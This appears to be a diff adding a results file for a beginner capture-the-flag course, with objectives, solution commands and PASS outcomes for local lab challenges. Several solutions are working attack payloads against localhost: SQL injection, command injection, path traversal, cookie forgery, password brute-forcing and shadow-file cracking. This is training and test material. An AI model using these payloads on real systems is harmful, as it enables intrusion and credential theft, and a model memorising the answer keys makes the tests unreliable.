@@ -1,0 +1,68 @@
+id,title,level,mode,skills,tools,service,objective,solution,flag_matches_hash,result,seconds,stderr_tail
+linux-01,Find the hidden file,0,guided,linux,,no,A flag is hidden in a file whose name starts with a dot. Find it and read it.,find . -name '.*' -type f -exec cat {} +,yes,PASS,0.2,
+linux-02,Locked file,0,guided,linux permissions,,no,Read flag.txt. Its permissions forbid it: fix them first.,chmod 000 flag.txt && (cat flag.txt 2>/dev/null || true) && chmod u+r flag.txt && cat flag.txt,yes,PASS,0.2,
+linux-03,Needle in a haystack,0,guided,linux,,no,"120 notes, one contains the flag. Search them all at once.",grep -rh MOBSEC notes/ | grep -o 'MOBSEC{[^}]*}',yes,PASS,0.4,
+linux-04,Count the errors,0,guided,linux logs,,no,How many ERROR lines does app.log contain? The flag is MOBSEC{number}.,"echo ""MOBSEC{$(grep ERROR app.log | wc -l)}""",yes,PASS,0.2,
+linux-05,Russian dolls,0,semi-guided,linux,file unzip,no,"package.tar holds an archive, which holds another one… Open them all.",tar xf package.tar && tar xzf middle.tar.gz && unzip -o -q inner.zip && cat flag.txt,yes,PASS,0.2,
+linux-06,The talkative process,0,semi-guided,linux,python3,yes,"Start the lab, then find the running program and read its command line.",sleep 1; ps -eo args | grep python3 | grep -v grep | grep -o 'MOBSEC{[a-z_]*}',yes,PASS,3.9,
+crypto-01,Decode the message,1,guided,crypto,xxd,no,Undo the three encodings of message.txt to read the flag.,base64 -d message.txt | xxd -r -p | tr 'A-Za-z' 'N-ZA-Mn-za-m',yes,PASS,0.2,
+crypto-02,The genuine backup,1,guided,crypto,,no,Find the backup whose SHA-256 matches the one in README.txt.,h=$(grep -o '[0-9a-f]\{64\}' README.txt); f=$(sha256sum backups/* | grep $h | awk '{print $2}'); grep MOBSEC $f,yes,PASS,0.2,
+linux-07,A second root,1,guided,linux,,no,"This copy of /etc/passwd hides a second account with UID 0, which makes it root. Its comment field is the flag.","awk -F: '$3 == 0 && $1 != ""root"" {print $5}' passwd",yes,PASS,0.2,
+linux-08,Debug mode,1,semi-guided,linux,,no,run.sh prints the flag only in debug mode. Read it and find how to switch that on.,MODE=debug ./run.sh,yes,PASS,0.2,
+linux-09,The 1337-byte file,1,semi-guided,linux,,no,"Among 61 files in data/, the flag is in the one that is exactly 1337 bytes.",cat $(find data -size 1337c),yes,PASS,0.3,
+net-03,Banner grab,1,guided,networking,python3 nc,yes,A service on 127.0.0.1:9002 introduces itself as soon as you connect.,sleep 1; nc -w 2 127.0.0.1 9002 </dev/null,yes,PASS,3.8,
+net-04,Which port?,1,semi-guided,networking,python3 nmap nc,yes,"A service listens somewhere between ports 9100 and 9200 on 127.0.0.1. Find it, then connect.",sleep 1; p=$(nmap -sT -p 9100-9200 127.0.0.1 | grep open | cut -d/ -f1); nc -w 2 127.0.0.1 $p </dev/null,yes,PASS,3.9,
+crypto-03,Caesar's key,2,semi-guided,crypto,,no,message.txt is a Caesar cipher with an unknown shift (not 13). Try them all.,"python3 -c ""s=open('message.txt').read()
+for k in range(1,26): print(''.join(chr((ord(c)-b-k)%26+b) if c.isalpha() else c for c in s for b in [65 if c.isupper() else 97]))"" | grep '^MOBSEC'",yes,PASS,0.2,
+crypto-04,Single-byte XOR,2,semi-guided,crypto programming,python3,no,Recover secret.bin. The key is one byte: 256 possibilities.,"python3 -c ""d=open('secret.bin','rb').read();k=d[0]^ord('M');print(bytes(b^k for b in d).decode())""",yes,PASS,0.2,
+crypto-05,Salt is not enough,2,unguided,crypto passwords programming,python3,no,A salted SHA-256 leaked. Find the password with words.txt. The flag is MOBSEC{password}.,"python3 -c ""
+import hashlib,re
+t=open('leak.txt').read();s=re.search('salt: (.*)',t)[1];h=re.search('password\): (.*)',t)[1]
+for w in open('words.txt').read().split():
+  if hashlib.sha256((s+w).encode()).hexdigest()==h: print('MOBSEC{'+w+'}')""",yes,PASS,0.3,
+logs-01,Who logged in at night?,2,semi-guided,logs linux,,no,"Read auth.log, find the night-time break-in and which account it used. Answer MOBSEC{account_ip}.","grep Accepted auth.log | grep ' 03:' | awk '{print ""MOBSEC{"" $9 ""_"" $11 ""}""}'",yes,PASS,0.2,
+logs-02,The SQL injection attempt,2,semi-guided,logs web,,no,Find who tried a SQL injection in access.log.,"grep -i 'union' access.log | awk '{print ""MOBSEC{"" $1 ""}""}'",yes,PASS,0.2,
+pass-01,Crack the hash,2,guided,crypto passwords,john,no,Find the password behind the MD5 hash with a wordlist attack.,"cp hash.txt /tmp/h.txt; john --format=raw-md5 --wordlist=words.txt /tmp/h.txt >/dev/null 2>&1; echo ""MOBSEC{$(john --show --format=raw-md5 /tmp/h.txt | head -1 | cut -d: -f2)}""",yes,PASS,0.8,
+pass-02,Brute-force the router,2,semi-guided,passwords web,python3 hydra curl,yes,Log in to the admin page on 127.0.0.1:8081 by trying the passwords of words.txt.,sleep 1; pw=$(hydra -l admin -P words.txt -s 8081 127.0.0.1 http-get / 2>/dev/null | grep -o 'password: [^ ]*' | cut -d' ' -f2); curl -s -u admin:$pw http://127.0.0.1:8081/,yes,PASS,8.0,
+pass-03,The locked archive,2,unguided,passwords linux,unzip,no,Open secret.zip.,"for w in $(cat words.txt); do unzip -o -q -P ""$w"" secret.zip 2>/dev/null && break; done; cat flag.txt",yes,PASS,0.3,
+pass-04,The shadow file,2,semi-guided,passwords linux,john,no,A copy of /etc/shadow leaked. Crack brahim's password ($6$ = SHA-512 crypt). Flag: MOBSEC{password}.,"cp shadow /tmp/sh.txt; john --format=sha512crypt --wordlist=words.txt /tmp/sh.txt >/dev/null 2>&1; echo ""MOBSEC{$(john --show --format=sha512crypt /tmp/sh.txt | grep brahim | cut -d: -f2)}""",yes,PASS,1.4,
+prog-01,Too fast for humans,2,semi-guided,programming networking,python3,yes,"The service on 127.0.0.1:9003 asks 30 additions, 2 seconds each. Write a script.","sleep 1; python3 -c ""
+import socket
+f=socket.create_connection(('127.0.0.1',9003)).makefile('rw')
+while True:
+  l=f.readline(); print(l,end='')
+  if '?' not in l: break
+  a,b=l.split(' = ')[0].split(' + '); f.write(str(int(a)+int(b))+'\n'); f.flush()""",yes,PASS,3.9,
+web-01,Hidden admin page,3,semi-guided,web http,python3 curl,yes,A shop runs on http://127.0.0.1:8080. Its admin page is not linked anywhere. Find it.,sleep 1; curl -s http://127.0.0.1:8080/robots.txt | grep Disallow | awk '{print $2}' | xargs -I{} curl -s http://127.0.0.1:8080{},yes,PASS,3.8,
+web-02,Hidden folder,3,semi-guided,web,python3 ffuf curl,yes,A site on 127.0.0.1:8082 hides a folder. Find it with the names in paths.txt.,sleep 1; d=$(ffuf -s -u http://127.0.0.1:8082/FUZZ/ -w paths.txt -mc 200 2>/dev/null | head -1); curl -s http://127.0.0.1:8082/$d/,yes,PASS,7.0,
+web-03,Read the headers,3,guided,web http,python3 curl,yes,The page on 127.0.0.1:8083 looks empty. Its HTTP headers are not.,sleep 1; curl -si http://127.0.0.1:8083/,yes,PASS,3.8,
+web-04,Promote yourself,3,semi-guided,web http,python3 curl,yes,The site on 127.0.0.1:8084 decides who is admin from a cookie you control.,sleep 1; curl -s -b 'role=admin' http://127.0.0.1:8084/,yes,PASS,3.8,
+web-05,Read the source,3,guided,web,python3 curl,yes,The page on 127.0.0.1:8085 shows only 'Welcome'. Its HTML says more.,sleep 1; curl -s http://127.0.0.1:8085/,yes,PASS,3.8,
+web-06,Someone else's profile,3,semi-guided,web,python3 curl,yes,You are user 5 on 127.0.0.1:8086/profile?id=5. Can you read the other profiles?,sleep 1; curl -s 'http://127.0.0.1:8086/profile?id=0',yes,PASS,3.8,
+web-07,SQL injection login,3,semi-guided,web sqli,python3 curl,yes,Log in as admin on 127.0.0.1:8087 without knowing the password.,"sleep 1; curl -s -d ""user=admin' --&password=x"" http://127.0.0.1:8087/login",yes,PASS,3.8,
+web-08,Command injection,3,semi-guided,web,python3 curl,yes,The 'network checker' on 127.0.0.1:8088 puts your input into a shell command. Read flag.txt through it.,sleep 1; curl -s 'http://127.0.0.1:8088/check?host=x;cat%20flag.txt',yes,PASS,3.8,
+web-09,Forge the token,3,unguided,web crypto,python3 curl,yes,127.0.0.1:8089 gives you a session token. Become admin.,"sleep 1; curl -s -b ""token=$(printf '{""user"": ""admin""}' | base64)"" http://127.0.0.1:8089/",yes,PASS,3.8,
+web-10,Path traversal,3,semi-guided,web,python3 curl,yes,"127.0.0.1:8090/download serves files from public/. The flag is in secret/flag.txt, next to it.",sleep 1; curl -s 'http://127.0.0.1:8090/download?file=../secret/flag.txt',yes,PASS,3.8,
+net-01,Talk to the service,4,unguided,networking,python3 nc,yes,"Something listens on 127.0.0.1. Find the port, talk to it, get the flag.",sleep 1; printf 'HELLO\n' | nc -w 2 127.0.0.1 9001,yes,PASS,3.8,
+net-02,Sniffed password,4,semi-guided,networking,tcpdump,no,capture.pcap recorded a login over plain HTTP. Read the password.,tcpdump -r capture.pcap -A 2>/dev/null | grep -o 'password=MOBSEC{[^}]*}' | cut -d= -f2,yes,PASS,0.8,
+net-05,Spot the scanner,4,semi-guided,networking logs,tcpdump,no,One address in traffic.pcap touched over a hundred ports. The flag is MOBSEC{its IP}.,"tcpdump -r traffic.pcap -n 2>/dev/null | awk '{print $3}' | cut -d. -f1-4 | sort | uniq -c | sort -rn | head -1 | awk '{print ""MOBSEC{"" $2 ""}""}'",yes,PASS,0.2,
+net-06,Split password,4,unguided,networking,tcpdump,no,An FTP login in ftp.pcap sent the password over several packets. Put it back together.,tcpdump -r ftp.pcap -A 2>/dev/null | tr -d '\n\r' | grep -o 'PASS MOBSEC{[^}]*}' | sed 's/.*\.\.\.//' ; strings ftp.pcap | tr -d '\n' | grep -o 'MOBSEC{[^}]*}',yes,PASS,0.8,
+sys-01,The writable cron job,5,guided,linux privesc,,no,root runs three scripts from cron. One of them anyone can modify: that is a way to become root. Find it.,cat $(find opt -perm -o+w -type f),yes,PASS,0.2,
+sys-02,What the shell remembers,5,semi-guided,linux privesc,,no,Samir typed a database password on the command line once. Find it in his home folder.,grep -o 'MOBSEC{[^}]*}' home/samir/.bash_history,yes,PASS,0.2,
+sys-03,Secrets in configs,5,semi-guided,linux privesc,,no,26 configuration files in srv/. One holds a password in clear text.,grep -ri password srv/,yes,PASS,0.2,
+sys-04,Sudo rules,5,guided,linux privesc,,no,Read sudoers: which program can karim run as root without a password?,"grep karim sudoers | awk -F/ '{print ""MOBSEC{"" $NF ""}""}'",yes,PASS,0.2,
+forensics-01,What's in the picture?,6,unguided,forensics,strings,no,Find the flag hidden in holiday.png.,strings holiday.png | grep -o 'MOBSEC{[^}]*}',yes,PASS,0.2,
+forensics-02,Not really a PDF,6,unguided,forensics,file unzip,no,report.pdf will not open as a PDF. What is it?,file report.pdf; unzip -o -q report.pdf && cat notes.txt,yes,PASS,0.2,
+forensics-03,Inside the Word file,6,semi-guided,forensics,unzip,no,notes.docx looks like a plain meeting note. Look inside the file itself.,unzip -o -q notes.docx && cat word/media/comment_backup.txt,yes,PASS,0.2,
+forensics-04,More than a picture,6,unguided,forensics,unzip xxd,no,cat.png is bigger than such a tiny image should be.,unzip -o -q cat.png 2>/dev/null; cat plans.txt,yes,PASS,0.2,
+logs-03,The brute force that worked,6,semi-guided,logs,,no,auth.log is full of failed logins. One attacker finally got in. The flag is MOBSEC{ip_user}.,"grep Accepted auth.log | awk '{print ""MOBSEC{"" $11 ""_"" $9 ""}""}'",yes,PASS,0.2,
+soc-01,Build the timeline,6,semi-guided,logs web,,no,Find when the attacker's web shell ran its first command.,"grep 'cmd=' access.log | head -1 | cut -d: -f2-4 | cut -d' ' -f1 | awk '{print ""MOBSEC{"" $1 ""}""}'",yes,PASS,0.2,
+adv-01,Reverse the checker,7,unguided,reversing programming,python3,no,"checker.py accepts exactly one password, which is the flag. Read the code and undo it.","python3 -c ""
+import re
+K=eval(re.search('K = (.*)',open('checker.py').read())[1])
+print(''.join(chr((k-i)^0x21) for i,k in enumerate(K))[::-1])""",yes,PASS,0.3,
+adv-02,Hidden in the pixels,7,unguided,forensics programming,python3,no,"image.ppm hides a message in the lowest bit of each colour byte, 8 bits per character, ending with a zero byte.","python3 -c ""
+d=open('image.ppm','rb').read().split(b'\n',3)[3]
+bs=[int(''.join(str(b&1) for b in d[i:i+8]),2) for i in range(0,len(d),8)]
+print(bytes(bs[:bs.index(0)]).decode())""",yes,PASS,0.2,
+adv-03,Chain the bugs,7,unguided,web,python3 curl,yes,The ops portal on 127.0.0.1:8091 has several small mistakes. Together they open /admin.,"sleep 1; c=$(curl -s http://127.0.0.1:8091/old/creds.bak); curl -s -H ""Authorization: Basic $c"" -b level=admin http://127.0.0.1:8091/admin",yes,PASS,3.8,
